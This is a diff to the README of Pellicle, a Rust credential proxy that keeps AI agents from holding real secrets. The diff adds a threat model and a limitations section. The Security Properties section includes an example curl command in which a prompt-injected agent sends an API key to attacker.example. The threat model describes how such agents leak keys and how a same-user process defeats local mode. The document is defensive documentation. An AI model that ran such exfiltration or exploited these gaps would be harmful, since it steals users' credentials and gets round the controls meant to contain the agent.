@@ -1,6 +1,8 @@
 # Pellicle (`pellicle`)
 
-Zero-trust credential proxy & MCP interceptor in Rust. Your `.env` holds only fake placeholder tokens (`pl_ph_*`) so an AI agent never touches a real secret. A local Rust HTTP/HTTPS MITM proxy and MCP JSON-RPC interceptor swap the real credential onto the wire at the last millisecond, pinned strictly to the destination host/MCP server and gated by revocable capability leases.
+Credential proxy & MCP interceptor in Rust. Your `.env` holds only fake placeholder tokens (`pl_ph_*`) so an AI agent does not need to touch a real secret. A Rust HTTP/HTTPS MITM proxy and MCP JSON-RPC interceptor swap the real credential onto the wire at the last millisecond, pinned strictly to the destination host/MCP server and gated by revocable capability leases.
+
+Read the threat model below before relying on this. In local mode Pellicle protects against accidental leakage. It does not isolate a hostile process running as your user. The remote `pellicle-vaultd` deployment is the actual trust boundary.
 
 ## Workspace Layout
 
@@ -47,7 +49,7 @@ cargo run --bin pellicle -- proxy \
 cargo run --bin pellicle -- lease revoke lease_... --reason "prompt injection detected"
 ```
 
-## Isolated Container Deployment (Zero Vault on Worker Box)
+## Remote Vault Deployment (No Vault on Worker Box)
 
 Run `pellicle-vaultd` on a separate trusted control box:
 
@@ -67,10 +69,10 @@ pellicle \
   --remote-vault https://vaultd.internal:8900 \
   --vault-token "$PROXY_TOKEN" \
   --vault-ca vaultd-ca.crt \
-  proxy --listen 0.0.0.0:8800 --lease-token "$LEASE_TOKEN"
+  proxy --listen 0.0.0.0:8800 --lease-token "$LEASE_TOKEN" --proxy-auth-token "$PROXY_AUTH_TOKEN"
 ```
 
-Inside the isolated worker container:
+Inside the worker container (which you must isolate yourself, for example with a container or VM boundary Pellicle does not provide):
 - No `vault.enc`, no `master.key`, no `ca.key`, and no real credentials exist on disk or in environment variables.
 - Only `.env` (fake `pl_ph_*` placeholders), `HTTPS_PROXY=http://egress-proxy:8800`, and `SSL_CERT_FILE=/etc/pellicle/ca.crt` (public CA certificate only) are present.
 
@@ -89,7 +91,90 @@ pellicle mcp-wrap \
 
 ## Security Properties
 
-- **Unpinned host exfiltration**: If a prompt-injected agent runs `curl https://attacker.example -H "Authorization: Bearer $OPENAI_API_KEY"`, the proxy does not swap the placeholder—only the dummy string `pl_ph_...` hits the wire (or `403` in `--exfil-mode block`).
+- **Unpinned host exfiltration**: If a prompt-injected agent runs `curl https://attacker.example -H "Authorization: Bearer $OPENAI_API_KEY"`, the proxy does not swap the placeholder: only the dummy string `pl_ph_...` hits the wire (or `403` in `--exfil-mode block`).
 - **Response scrubbing**: Real secrets echoed in upstream HTTP headers/bodies or MCP JSON-RPC results are scrubbed back to their placeholders before reaching the agent.
 - **Anti-domain-fronting**: Inner HTTP `Host` headers and URIs must strictly match the TLS `CONNECT` authority (`421 Misdirected Request` otherwise).
 - **Least-privilege remote vault**: `proxy_token` can only call `/v1/resolve` and `/v1/audit`; it cannot list secrets, read metadata, or mint/revoke leases.
+
+## Threat Model
+
+Pellicle has two very different modes. Do not confuse them.
+
+### Local mode (`pellicle init`, `pellicle run`, local proxy)
+
+Local mode protects against **accidental leakage**:
+
+- The agent environment holds placeholder tokens, not real secrets, so a
+  prompt injected agent that dumps its environment or sends its API key to
+  an attacker host only leaks a dummy string.
+- `pellicle run`, `pellicle sandbox` (egress shaping, see below) and
+  `pellicle mcp-wrap` spawn children with a sanitized environment built
+  from an allowlist (`PATH`, `HOME`, `TERM`, `LANG`, and similar). Real
+  secrets, `PELLICLE_MASTER_KEY`, and vault or lease tokens from your
+  shell environment are never passed through. Extra variables can be
+  passed explicitly with `--pass-env NAME`, and credential shaped names
+  are refused even then.
+- State lives in a `0700` directory with `0600` key files created with
+  `O_EXCL`, so other local users cannot read the vault, master key, or
+  CA key.
+
+Local mode does **not** protect against a hostile process running as
+your user (the same UID). Such a process can read `.pellicle/master.key`
+and `.pellicle/vault.enc` and decrypt every secret, read the CA key and
+mint certificates, inspect the proxy process, or simply ask the proxy to
+resolve placeholders for pinned hosts while a lease is active. File
+permissions do not help against the same UID. If the agent might be
+actively hostile, do not run it as your user on a box that holds the
+vault.
+
+Warnings you will see, and should heed:
+
+- If the master key sits beside the vault it decrypts (the default
+  `.pellicle/` layout), Pellicle warns loudly. Moving the key elsewhere
+  only helps against partial disclosure of one directory; it does not
+  stop a same-UID process.
+- If the master key is supplied via `PELLICLE_MASTER_KEY` or the command
+  line, Pellicle warns loudly. Environment variables are readable by
+  same-user processes and tend to leak into logs and child processes.
+
+### Remote mode (`pellicle-vaultd` on a separate trusted host)
+
+Remote mode is the trust boundary. Run `pellicle-vaultd` on a host the
+agent cannot read, with TLS and distinct proxy and admin tokens of at
+least 32 characters. The worker box then holds no vault, no master key,
+and no CA key: only placeholders, a lease token, and a proxy-scoped
+vault token that can resolve pinned placeholders but cannot list or
+extract secrets. You still need a real isolation boundary (container,
+VM, separate user, separate host) between the agent and the proxy or
+vault token; Pellicle does not provide one.
+
+### `pellicle sandbox` is egress shaping, not a sandbox
+
+The `sandbox` command (alias `egress`) builds a Linux network namespace
+whose TCP egress is transparently redirected through the MITM proxy, and
+drops the child back to the invoking user (`SUDO_UID`) after using root
+to build the namespace. It shapes network egress only. The child shares
+the host filesystem, runs as your user, and can read anything your user
+can read, including local Pellicle state. It does not isolate a hostile
+same-user process. The name is kept for compatibility; treat it as
+egress shaping.
+
+## Limitations
+
+- Same-UID hostile code defeats local mode completely, as described
+  above. There is no in-process or same-user isolation claim.
+- A lease is a bearer capability. Anyone who obtains a lease token can
+  use it for its scoped secrets and hosts until it expires or is
+  revoked. Revocation is live: the vault reloads on change under a file
+  lock, so revoking from another CLI process takes effect for a running
+  proxy.
+- The MITM proxy can only swap credentials it can see. Certificate
+  pinning by an upstream client, non-HTTP protocols, and traffic that
+  bypasses the proxy (in local `run` mode, anything ignoring proxy
+  environment variables) are not intercepted.
+- Response scrubbing covers exact and percent-encoded echoes of swapped
+  secrets. Transformed echoes (for example base64 or split across
+  chunks in a streaming response) may not be scrubbed.
+- DNS is resolved by the proxy and private or reserved destinations are
+  denied by default, but Pellicle is not a general egress firewall:
+  combine it with network policy if you need one.
